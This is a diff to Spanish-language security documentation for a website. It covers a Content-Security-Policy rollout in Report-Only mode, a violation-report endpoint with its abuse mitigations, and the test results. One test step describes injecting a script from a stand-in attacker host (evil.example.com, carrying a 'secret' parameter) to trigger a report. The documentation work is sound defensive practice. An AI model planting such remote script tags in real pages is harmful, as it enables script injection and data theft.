@@ -54,12 +54,71 @@ Se aplican en `src/middleware.ts` (`SECURITY_HEADERS`) a las respuestas del Work
 | `Referrer-Policy` | `strict-origin-when-cross-origin` |
 | `Permissions-Policy` | Geolocalización, micrófono y cámara desactivados |
 | `X-Frame-Options` | `SAMEORIGIN` en `SECURITY_HEADERS` y `public/_headers`. Implementado el 2026-11-28, auditado y aprobado (2026-11-29) |
-| `Content-Security-Policy` | **No definida** |
+| `Content-Security-Policy` | `frame-ancestors 'self'; base-uri 'self'; object-src 'none'` (bloquea; **sin** `script-src`, `default-src` ni estilos). **Pendiente de auditoría, sin desplegar** (§3b) |
+| `Content-Security-Policy-Report-Only` | Política estricta de scripts (hashes + `'strict-dynamic'`); **solo informa, no bloquea**. La genera el build en `dist/client/_headers`. **Pendiente de auditoría, sin desplegar** (§3b) |
 | Respuestas privadas del panel | `Cache-Control: private, no-store`, `X-Robots-Tag: noindex, nofollow` y `Referrer-Policy: no-referrer` (`privateHeaders`) |
 
 Antes de este cambio en el repo, se comprobó con `curl -I` el 2026-11-28 en la página principal: aparecen HSTS, `nosniff`, `Referrer-Policy` y `Permissions-Policy`; no aparecen CSP ni `X-Frame-Options`.
 
 Desde el 2026-11-28, `tests/security-headers.test.ts` comprueba las cabeceras en la respuesta del middleware y en la regla global de `public/_headers`. auditado y aprobado (2026-11-29).
+
+## 3b. CSP en modo Report-Only (rama `seguridad/ctpv-csp-reportonly`; pendiente de auditoría, sin desplegar)
+
+### Por qué Report-Only y no bloqueo
+
+El sitio sirve anuncios de Google AdSense (`BaseLayout.astro`). La página oficial de Google ([support.google.com/adsense/answer/16283098](https://support.google.com/adsense/answer/16283098)) dice que AdSense **solo** admite una CSP estricta, que **no** admite listas de dominios porque los dominios del código de AdSense cambian con el tiempo, que no seguirla «puede interrumpir la publicación de anuncios», y recomienda probar con `Content-Security-Policy-Report-Only`. **Matiz (auditoría):** el ejemplo literal de Google usa un **nonce** por petición (con `'unsafe-inline'`, `'unsafe-eval'` y `base-uri 'none'`), que el HTML estático de este sitio no puede dar. La política de este repo usa **hashes** en lugar de nonce, sin `'unsafe-eval'` y con `base-uri 'self'`: es una variante pensada para medir, **no** la política literal de Google. La rama anterior `seguridad/ctpv-csp` (commit `d30cb4b`, lista de dominios de Google en bloqueo) queda **descartada para aplicarse**. Decisión del dueño: publicar la política en Report-Only, medir con tráfico real y decidir después. Nota del 2026-12-01: el sitio **no sirve anuncios por ahora**, así que la urgencia de la política estricta es baja; la parte que bloquea no depende de AdSense.
+
+### Qué se envía
+
+| Cabecera | Valor | Dónde |
+| --- | --- | --- |
+| `Content-Security-Policy` (bloquea) | `frame-ancestors 'self'; base-uri 'self'; object-src 'none'` | `src/middleware.ts` y `public/_headers` (se repiten) |
+| `Content-Security-Policy-Report-Only` (solo informa) | `script-src 'sha256-…' … 'strict-dynamic' https:; object-src 'none'; base-uri 'self'; form-action 'self'; report-uri /api/csp-report` | Se **añade en el build** a `dist/client/_headers` (`scripts/csp-report-only.mjs`); no está en `public/_headers` porque los hashes salen del HTML construido |
+
+Por qué la parte que bloquea no afecta a AdSense: `frame-ancestors 'self'` hace lo mismo que el `X-Frame-Options: SAMEORIGIN` que ya se envía y solo limita quién incrusta **este** sitio (los anuncios no lo incrustan); `base-uri 'self'` y `object-src 'none'` son los que la propia política recomendada por Google incluye. No hay `default-src`, `script-src`, `style-src`, `img-src`, `connect-src` ni `frame-src`. `form-action` se deja **solo** en Report-Only por duda (marcos de anuncios que heredan la política, como `about:blank`). No se hizo ninguna comprobación contra los servidores de Google (el entorno no los alcanza): la justificación es de diseño, no de medición. Se descartó una CSP de estilos (AdSense inyecta estilos; no aporta nada contra scripts).
+
+### Cambios en el sitio para que la política sea limpia
+
+- **Cargador de AdSense: NO se toca.** La etiqueta `<script is:inline async src=…adsbygoogle.js?client=ca-pub-5094917394495886 crossorigin="anonymous">` de `BaseLayout.astro` sigue **idéntica byte a byte** a la de `main` (condición de la segunda auditoría, H9: en Report-Only no hace falta cambiarla, y un `<script>` creado por JavaScript podría no ser reconocido por el verificador de código de AdSense ni por el escáner de precarga). Una prueba compara la línea con `origin/main`. Consecuencia esperada: con `'strict-dynamic'` esa etiqueta, y todo lo que AdSense cargue desde ella, **se informará como violación** (ver abajo). Es ruido esperado, no un fallo.
+- Sin atributos `on*=`: el `onload` de las hojas de fuentes pasó a un script en línea (`ASYNC_STYLES_SCRIPT`, con `data-async-css`) y los `onsubmit="return false"` de `DogAgeTool` y `ProcesionariaRecursos` a `addEventListener('submit', …)`.
+- Se probó subir `vite.build.assetsInlineLimit` para dejar más scripts en línea, pero **se descartó** (auditoría H1): metía todo el CSS dentro de cada HTML (portada de 127 KB a 310 KB, sin caché de CSS). Astro sigue con su valor por defecto; los scripts de página con importaciones quedan como archivos `/_astro/*.js`.
+
+### Cómo leer los informes
+
+1. Cloudflare → Workers y Pages → `cuidatuperroviejo` → **Observability** (Registros). `observability.enabled` está en `true` en `wrangler.jsonc`.
+2. Filtrar por el texto `csp_violation`. Cada línea es un JSON: `event`, `directive`, `blockedURI`, `documentURI`, `sourceFile`, `line`, `disposition` (siempre sin query ni fragmento; no se guarda IP, cookies, muestra de código ni cabeceras).
+3. Agrupar por `directive` + `blockedURI`. `blockedURI: "inline"` es un script en línea sin hash; un host de Google es el cargador o algo que AdSense pidió.
+
+No se escribe en D1: los registros viven lo que dure la retención de los registros del Worker.
+
+### Qué se espera ver (y por qué)
+
+- **Scripts propios `/_astro/*.js` y `/pagefind/*.js`** (SiteSearch, AssistantChat, el buscador y los de cada herramienta, con sus módulos importados): con `'strict-dynamic'` un `<script src>` escrito en el HTML se informa aunque sea del propio sitio, porque `'self'` y los hosts se ignoran. Es **determinista** y no aporta información (la auditoría lo confirma: con HTML estático la política estricta en bloqueo probablemente no sea viable sin rediseñar cómo se cargan esos scripts); el endpoint **no los registra** (`isKnownFirstPartyNoise`; solo rutas `/_astro/` y `/pagefind/` con extensión `.js`), aunque el navegador los envíe. **Hallazgo:** una política realmente estricta en modo bloqueo exigiría que esos scripts también fueran en línea (con hash) o llevaran nonce por petición (que el HTML estático no puede dar). Es trabajo de una fase posterior, no de esta.
+- **Turnstile** (`challenges.cloudflare.com`, solo `/contacto`) y el **script de analítica de Cloudflare** (`static.cloudflareinsights.com`, lo inyecta el borde si está activado): se informarán mientras no se carguen desde un script con hash.
+- **AdSense (cuando haya anuncios):** la etiqueta estática del cargador y lo que Google cargue después se informarán en cada página con anuncios; el endpoint **no** lo filtra para no ocultar qué cargaría el bloqueo. Hoy el sitio no sirve anuncios, así que no se espera nada. Con la etiqueta estática no se puede medir si el cargador sería confiable bajo la política estricta: eso exige decidir **aparte** cómo cargar AdSense con una CSP estricta (p. ej. un cargador en línea con hash, como se probó y se descartó en esta rama) y probarlo con ingresos reales.
+
+### Criterio para pasar a bloqueo (propuesta, a decidir con el dueño)
+
+Todas a la vez: (1) al menos **14 días** seguidos de tráfico real con **cero violaciones nuevas de origen legítimo** en los registros (`blockedURI: inline` o cualquier host de Google, Cloudflare o propio fuera del ruido conocido); (2) los scripts propios de `/_astro/` y Turnstile resueltos (en línea con hash, o carga desde un script confiable); (3) decidida y probada **aparte** la forma de cargar AdSense con CSP estricta (comparando ingresos e impresiones antes y después); (4) auditoría independiente y autorización explícita del dueño. Si Google cambia su código y aparecen violaciones nuevas, el modo bloqueo no debe activarse hasta revisarlas.
+
+### Riesgos
+
+- **Cargador de AdSense:** no se modifica (ver arriba). El riesgo para los ingresos de esta rama se limita a que la cabecera Report-Only existe; al no bloquear, no debe afectar a los anuncios. Si tras desplegar hubiera cualquier anomalía en anuncios, quitar la cabecera en `scripts/csp-report-only.mjs`.
+- **Abuso del endpoint `/api/csp-report`:** es público y sin autenticación (los navegadores no pueden autenticarse). Mitigaciones: solo POST; tipos `application/csp-report`, `application/reports+json` o `application/json` (415); cuerpo máximo de 8 KB (413) incluso con `Content-Length` falso; se examinan hasta 50 informes por petición, se descarta el ruido conocido y se registran como máximo 5; límite `CSP_REPORT_LIMIT` (**60** por minuto por huella de IP; 429; se subió desde 30 porque cada carga de página emite varios POST de ruido); campos acotados y sin query; respuesta 204 sin cuerpo y `Cache-Control: no-store`. **Matiz de métodos y tipos:** la comprobación de origen que Astro aplica antes de llegar a la ruta responde **403** (no 405/415) a un `PUT` o a un `POST` con `text/plain` o formulario sin cabecera de contenido adecuada; los 405/415 propios de la ruta solo se ven cuando esa comprobación no interviene. **Riesgo residual:** alguien con muchas IPs puede llenar los registros con informes falsos (el contenido no es fiable: no usarlo para decisiones de seguridad, solo para medir); un informe falsificado con la ruta `/_astro/` o `/pagefind/` del propio `documentURI` se descarta sin registrar (solo se oculta a sí mismo; los informes de hosts ajenos sí se registran); y cada petición cuenta como invocación del Worker (`/api/*` se ejecuta primero en el Worker). **Cada visita a una página puede enviar varios informes** (ruido conocido de arriba, que el endpoint descarta pero igualmente invoca el Worker). El plan del Worker es de pago y el tráfico actual es casi solo del dueño, así que no se espera problema; aun así, vigilar el consumo la primera semana y, si es alto, quitar la cabecera Report-Only en `scripts/csp-report-only.mjs`.
+- La cabecera Report-Only cabe en **una línea de `_headers`** (límite de 2000 caracteres de Cloudflare); crece con cada script en línea distinto. Si se supera, el build **omite** la cabecera con un aviso en lugar de romper el despliegue; `tests/csp-report-only.test.ts` lo comprueba sobre `dist/client`.
+- Las cabeceras del Report-Only no se aplican a las respuestas del Worker (panel de administración), solo a las páginas estáticas.
+
+### Pruebas y verificación (2026-11-30, implementador)
+
+`tests/csp-report-only.test.ts`: política (Report-Only, sin comodines ni `unsafe-*` en `script-src`, hashes sin duplicar), la cabecera que bloquea sin scripts, `_headers` y middleware, etiqueta de AdSense idéntica a la de `main`, build (cada script en línea tiene su hash y no queda ningún `on*=`) y el endpoint (método, tipo, tamaño, 204, registro acotado sin query ni PII, límite de ritmo, sin D1/KV/cookies). 
+Verificación en navegador (Chromium con Playwright, build servido con `wrangler dev` y Worker real de workerd; Google simulado con un stub):
+
+- **47 páginas × 2 anchos (1280 y 390 px), 94 cargas** con clics (menú móvil, buscador, botón principal): **0 peticiones propias bloqueadas, 0 errores de página**. Ninguna violación de scripts en línea del propio sitio (`blockedURI: inline`). Esta medición se hizo con un cargador de AdSense alternativo que luego se descartó; con la etiqueta original, la etiqueta de AdSense añade una violación esperada por página.
+- **Confianza de `'strict-dynamic'` (medición con el cargador alternativo descartado):** el script en línea con hash que cargaba el stub de AdSense creaba a su vez otro script de `pagead2.googlesyndication.com` **sin violación**. Con la etiqueta estática original esa confianza no existe, por eso se informará.
+- **Violaciones observadas** (todas modo `report`, nada se bloquea): los scripts propios `/_astro/*.js` y sus módulos, `/pagefind/pagefind.js` (48 páginas) y Turnstile en `/contacto`; es el ruido esperado de arriba.
+- **Violación provocada** en `/contacto` (un `<script>` en línea sin hash y un `<script src="https://evil.example.com/x.js?secret=1">`, ambos insertados por el analizador): se ejecutan igual (Report-Only no bloquea) y el navegador envió informes reales por `report-uri` (`application/csp-report`) a `POST /api/csp-report` (204). Registro resultante, p. ej. `{"event":"csp_violation","directive":"script-src-elem","blockedURI":"https://evil.example.com/x.js","documentURI":"http://localhost:4322/contacto","sourceFile":"","line":0,"disposition":"report"}`, **sin** `?secret=1`; los `/_astro/` no se registraron.
+
+**No verificado:** anuncios reales de AdSense (sin red a Google en el entorno de pruebas; además el sitio no sirve anuncios por ahora); la cabecera en el borde real de Cloudflare (se probó con `wrangler dev`, que interpreta `_headers`); Firefox y Safari; el efecto de Rocket Loader u otros minificadores del borde sobre los hashes; y la inyección del script de analítica de Cloudflare. **Entrega de informes:** se envía solo `report-uri` (se retiró `report-to` y `Reporting-Endpoints`, auditoría H4: con ambos Chrome usa `report-to`, que en las pruebas no entregó nada). La entrega por `report-uri` se probó con un navegador real contra el Worker de workerd; **en producción (HTTPS) hay que confirmar que llegan informes** en los primeros días.
 
 ## 4. Panel de administración (`/admin`, `/api/admin`)
 
@@ -157,7 +216,7 @@ Revisó un auditor independiente de quien implementó (implementó Codex; audita
 Ordenados por valor frente a esfuerzo. Al resolver uno, se mueve a la tabla que corresponda con su fecha.
 
 1. ~~Sustituir el acceso Basic del panel por Cloudflare Access~~: implementado el 2026-11-30 en la rama `seguridad/ctpv-access`, **auditada y aprobada; desplegada y verificada en producción el 2026-11-30** (§4b).
-2. Definir una política `Content-Security-Policy` para el sitio.
+2. ~~Definir una política `Content-Security-Policy` para el sitio~~: **en modo solo-informe** (Report-Only), pendiente de auditoría y de despliegue (§3b). Pasar a bloqueo es una decisión posterior, con el criterio de §3b.
 3. **Revisar registros DNS heredados:** `ftp` y `mail` (CNAME al raíz), registros `_caldav` y `_carddav`, y un `ip4:91.223.82.72` en el SPF que autoriza una IP del hosting anterior. Si ya no se usan, quitarlos reduce superficie. No se tocó nada en esta ronda.
 4. ~~Desactivar `workers_dev` y `preview_urls`~~: hecho en la misma rama (§4b): **auditada y aprobada; desplegada y verificada en producción el 2026-11-30**.
 5. Añadir Dependabot y un paso de revisión de dependencias al CI (`audit:*` en `package.json` son auditorías de contenido, no de dependencias).
@@ -180,6 +239,12 @@ Ordenados por valor frente a esfuerzo. Al resolver uno, se mueve a la tabla que 
 Este sitio envía `Strict-Transport-Security` con `includeSubDomains` en el repo (`src/middleware.ts` y `public/_headers`). Los navegadores que lo han visto **obligan a usar HTTPS en el dominio y en todos sus subdominios** durante la duración de `max-age`, y sin opción de «continuar de todos modos» si el certificado falla. No se puede retirar a los visitantes que ya lo guardaron: solo caduca (o se renueva con `max-age=0` cuando vuelven a visitar el sitio por HTTPS).
 
 **Antes de crear cualquier subdominio** (por ejemplo `dev.`, `panel.`, `staging.`): comprobar que sirve HTTPS con un certificado válido. En Cloudflare, el certificado gratuito cubre el dominio y **un solo nivel** de subdominio (`panel.dominio.com` sí; `a.panel.dominio.com` no, saldría con error de certificado y quedaría inaccesible). Un servidor propio solo con HTTP, un panel de una máquina local o un host de un tercero sin HTTPS dejarían de abrirse en los navegadores que ya visitaron el sitio. No añadir `preload` sin una decisión expresa del dueño.
+
+## Regla: los cambios de seguridad que tocan el build van por pull request
+
+El CI (`.github/workflows/ci.yml`) solo corre en `pull_request`. La CSP Report-Only (commit `e082dbd`) se integró en la rama sin pasar por un PR y rompió en silencio el paso «Verificar descubrimiento agent-readiness» de **todos** los PR posteriores: el build añade un bloque a `dist/client/_headers` y `discovery.mjs check` exigía igualdad exacta con `public/_headers`. Cualquier cambio de seguridad que modifique el build (integraciones de Astro, cabeceras generadas, `_headers`, `wrangler.jsonc`) debe ir por PR para que el CI corra **antes** de llegar a `main`. Si cambia lo que el build escribe, la comprobación del CI se actualiza en el mismo PR.
+
+Contrato actual del `_headers` construido: **reglas de `public/_headers` + exactamente el bloque `/*` con una única línea `Content-Security-Policy-Report-Only`** que produce `composeBuiltHeaders` (`scripts/csp-report-only.mjs`, con los hashes del HTML construido). `discovery.mjs check` reconstruye ese texto con la misma función y exige igualdad byte a byte; una línea extra, un bloque duplicado o movido, un hash que no corresponda al HTML o una `Content-Security-Policy` distinta fallan (`tests/agent-readiness/discovery.test.mjs`).
 
 ## Sin verificar
 
@@ -209,3 +274,6 @@ No se comprobó en esta revisión; no se debe dar por aplicado ni por ausente:
 | 2026-11-28 | Validación de origen en cuatro POST públicos, límites de contacto y feedback, y protección anti-incrustación con pruebas locales. auditado y aprobado (2026-11-29) y de verificación en producción. |
 | 2026-11-30 | Panel con Cloudflare Access: guarda única `guardAdmin` con verificación del JWT (`jose`), retirada de Basic Auth del código, `workers_dev` y `preview_urls` desactivados. **auditada y aprobada; desplegada y verificada en producción el 2026-11-30** (rama `seguridad/ctpv-access`). |
 | 2026-11-30 | `seguridad/ctpv-access` auditada de forma independiente (sin bloqueantes) e integrada a `main`; aplicación de Access creada en Cloudflare; alias `workers.dev` cerrado. Verificado en producción sin credenciales. Falta el inicio de sesión real del dueño. |
+| 2026-12-01 | CSP en modo Report-Only (hashes + `'strict-dynamic'`) y cabecera mínima que sí bloquea (`frame-ancestors`, `base-uri`, `object-src`) y endpoint `/api/csp-report` con `CSP_REPORT_LIMIT` (rama `seguridad/ctpv-csp-reportonly`). La etiqueta de AdSense **no se modifica**. Auditoría independiente: aprobada con reservas (`docs/auditoria-csp-reportonly.md`); reservas H1–H8 corregidas. **Pendiente de despliegue; sin desplegar.** Sustituye a `seguridad/ctpv-csp`. |
+| 2026-12-01 | Segunda auditoría independiente (2026-12-01): aprobada con la condición del cargador de AdSense (revertido a la etiqueta original de `main`). |
+| 2026-12-02 | Arreglo del CI: `discovery.mjs check` acepta exactamente el bloque Report-Only generado por el build (igualdad exacta contra fuente + bloque) y se documenta que los cambios de seguridad que tocan el build van por PR (rama `fix/ci-headers-report-only`). **Pendiente de auditoría; sin desplegar.** |
